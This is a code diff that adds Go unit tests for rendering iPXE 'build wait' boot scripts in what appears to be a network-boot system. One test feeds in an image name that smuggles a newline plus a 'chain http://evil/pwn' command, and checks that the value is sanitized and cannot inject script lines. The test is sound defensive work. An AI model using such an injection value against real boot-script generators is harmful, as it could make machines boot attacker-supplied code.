@@ -161,6 +161,34 @@ func TestRenderArchMissingSanitizesInput(t *testing.T) {
 	}
 }
 
+func TestRenderBuildWait(t *testing.T) {
+	got := RenderBuildWait("k8s-nvidia-x86_64", "http://h:8080/boot/aa:bb.cc:dd:ee:ff:00.ipxe", 30)
+	want := "#!ipxe\n" +
+		"echo FastFarm: building image \"k8s-nvidia-x86_64\" -- retrying in 30s...\n" +
+		"sleep 30\n" +
+		"chain http://h:8080/boot/aa:bb.cc:dd:ee:ff:00.ipxe"
+	if got != want {
+		t.Fatalf("build-wait script mismatch\ngot:\n%s\nwant:\n%s", got, want)
+	}
+	if ScriptBuildWait != "build_wait" {
+		t.Errorf("ScriptBuildWait = %q, want build_wait", ScriptBuildWait)
+	}
+}
+
+func TestRenderBuildWaitDefaultsAndSanitizes(t *testing.T) {
+	got := RenderBuildWait("bad\nchain http://evil/pwn;${net0/mac}", "http://h:8080/boot/node.ipxe", 0)
+	want := "#!ipxe\n" +
+		"echo FastFarm: building image \"bad?chain?http???evil?pwn???net0?mac?\" -- retrying in 30s...\n" +
+		"sleep 30\n" +
+		"chain http://h:8080/boot/node.ipxe"
+	if got != want {
+		t.Fatalf("sanitized/default build-wait script mismatch\ngot:\n%s\nwant:\n%s", got, want)
+	}
+	if lines := strings.Split(got, "\n"); len(lines) != 4 {
+		t.Fatalf("hostile image name injected script lines: %q", got)
+	}
+}
+
 func TestRenderScriptDispatch(t *testing.T) {
 	disc := DiscoveryParams{BaseURL: "http://b:8080", KernelPath: "/d/k", InitrdPath: "/d/i"}
 	img := ImageParams{KernelURL: "http://b:8080/k", InitrdURL: "http://b:8080/i", RootfsURL: "http://b:8080/r"}
